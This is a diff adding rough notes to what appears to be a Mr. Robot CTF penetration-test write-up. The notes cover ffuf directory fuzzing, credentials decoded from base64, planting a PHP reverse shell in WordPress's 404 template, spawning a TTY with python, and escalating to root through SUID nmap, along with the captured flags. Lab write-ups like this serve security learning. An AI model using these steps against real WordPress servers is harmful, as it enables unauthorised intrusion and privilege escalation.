@@ -96,17 +96,64 @@ So we will manually check the website and try some hidden endpoints  like /robot
 
 ```bash
 ffuf -w /usr/share/wordlists/seclists/Discovery/Web-Content/raft-medium-directories.txt:FUZZ -u http://<Target_IP>/FUZZ -c 
+
+
 ```
+
+```bash
+http://<Target_IP>/robots
+http://<Target_IP>/license
+http://<Target_IP>/wp-login.php
+
+wget http://10.48.141.242/fsocity.dic
+```
+
+```bash
+echo -n "ZWxsaW90OkVSMjgtMDY1Mgo=" | base64 -d
+```
+elliot:ER28-0652
+
+appearance --> editor --> 404.php edit --> Pentest monkey php
+
+
+http://10.49.129.143/wp-admin/404.php
+
+cd robot
+
+got key 2 but permission denied accept this one we got a hash file used crackstation to crack got this : abcdefghijklmnopqrstuvwxyz
+
+use python to smap tty : python3 -c 'import pty; pty.spawn("/bin/bash")'
+
+then su robot 
+password is : cracked md5 file
+now cat key-2 now got this 
+key 2 : 822c73956184f694993bede3eb39f959
+
+find / -perm -u=s -type f 2>/dev/null
+
+
+/usr/local/bin/nmap
+
+
+whoami
+root
+
+cd ../../root
+
+ls
+
+cat key-3-of-3.txt
+04787ddef27c3dee1ee161b21670b4e4
 
 **Findings:**
 - Open ports: 22,80,443
-- Services:
-- Technologies:
+- Services: WordPress
+- Technologies: WordPress
 - Directories / Endpoints: /robots, /license, /wp-login
 - Other observations:
 
 **Analysis:**
-[Explain what the findings suggest.]
+[Explain what the findings suggest.] After runnig `ffuf` i got multiple hidden directories which really very helpful. first i got */robots* as i go though this endpoint i got the first *key* and a dictionary file then downloaded both files (Key1 and Dictionary) using `wget` tool, then after this i check for diffirent endpoint which is */license* i go through this and got something intersting , i got base 64 string. after decoding i got Username and password (elliot:ER28-0652) after that i go to the */wp-login* directory and used that credential to login and finnaly got logged-in.
 
 ### 3.3 Vulnerability Identification
 
